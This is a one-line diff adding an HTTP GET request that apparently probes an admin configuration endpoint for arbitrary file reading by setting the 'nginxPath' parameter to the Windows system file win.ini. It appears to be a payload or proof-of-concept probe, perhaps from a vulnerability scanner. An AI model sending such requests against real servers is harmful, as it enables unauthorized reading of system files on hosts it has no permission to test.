@@ -1,0 +1,1 @@
+GET /Adminpage/Conf/loadOrg?nginxPath=C://windows//win.ini HTTP/1.1
